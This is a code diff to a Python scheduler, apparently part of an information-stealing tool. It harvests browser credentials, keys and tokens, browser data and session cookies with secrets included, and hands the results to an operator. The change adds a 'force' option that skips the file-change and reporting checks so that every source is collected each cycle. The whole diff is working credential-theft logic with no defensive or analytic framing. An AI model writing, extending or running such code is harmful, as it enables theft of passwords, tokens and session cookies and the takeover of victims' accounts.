@@ -86,7 +86,9 @@ class HarvestScheduler:
         """Register a callback invoked with results after each harvest cycle."""
         self._on_results = fn
 
-    def run_harvest(self, sources: list[str] | None = None) -> list[dict[str, Any]]:
+    def run_harvest(
+        self, sources: list[str] | None = None, *, force: bool = False
+    ) -> list[dict[str, Any]]:
         """Run a single harvest cycle across enabled (or overridden) sources.
 
         Returns JSON-serialisable result dicts with secrets included (operator
@@ -96,7 +98,7 @@ class HarvestScheduler:
         active_sources = list(sources) if sources is not None else list(self._enabled_sources)
 
         if "browser_creds" in active_sources:
-            if not self._source_files_changed("browser_creds"):
+            if not force and not self._source_files_changed("browser_creds"):
                 logger.debug("Skipping browser_creds harvest — no file changes detected")
             else:
                 try:
@@ -104,7 +106,7 @@ class HarvestScheduler:
 
                     cred_harvester = BrowserCredentialHarvester()
                     creds = cred_harvester.harvest_all(include_secrets=True)
-                    if self._should_report(creds, "browser_creds"):
+                    if force or self._should_report(creds, "browser_creds"):
                         for c in creds:
                             c["harvest_type"] = "browser_credential"
                             c["timestamp"] = time.time()
@@ -113,7 +115,7 @@ class HarvestScheduler:
                     logger.debug("Browser credential harvest failed: %s", exc)
 
         if "keys" in active_sources:
-            if not self._source_files_changed("keys"):
+            if not force and not self._source_files_changed("keys"):
                 logger.debug("Skipping keys harvest — no file changes detected")
             else:
                 try:
@@ -121,7 +123,7 @@ class HarvestScheduler:
 
                     key_harvester = KeyHarvester()
                     keys = key_harvester.harvest_all(include_secrets=True)
-                    if self._should_report(keys, "keys"):
+                    if force or self._should_report(keys, "keys"):
                         for k in keys:
                             k["harvest_type"] = "key_or_token"
                             k["timestamp"] = time.time()
@@ -130,7 +132,7 @@ class HarvestScheduler:
                     logger.debug("Key harvest failed: %s", exc)
 
         if "browser_data" in active_sources:
-            if not self._source_files_changed("browser_data"):
+            if not force and not self._source_files_changed("browser_data"):
                 logger.debug("Skipping browser_data harvest — no file changes detected")
             else:
                 try:
@@ -138,7 +140,7 @@ class HarvestScheduler:
 
                     data_harvester = BrowserDataHarvester()
                     data = data_harvester.harvest_all()
-                    if self._should_report(data, "browser_data"):
+                    if force or self._should_report(data, "browser_data"):
                         for d in data:
                             d["harvest_type"] = "browser_data"
                             d["timestamp"] = time.time()
@@ -147,7 +149,7 @@ class HarvestScheduler:
                     logger.debug("Browser data harvest failed: %s", exc)
 
         if "session_cookies" in active_sources:
-            if not self._source_files_changed("session_cookies"):
+            if not force and not self._source_files_changed("session_cookies"):
                 logger.debug("Skipping session_cookies harvest — no file changes detected")
             else:
                 try:
@@ -155,7 +157,7 @@ class HarvestScheduler:
 
                     cookie_harvester = BrowserDataHarvester()
                     cookies = cookie_harvester.harvest_session_cookies()
-                    if self._should_report(cookies, "session_cookies"):
+                    if force or self._should_report(cookies, "session_cookies"):
                         for c in cookies:
                             c["harvest_type"] = "session_cookie"
                             c["timestamp"] = time.time()
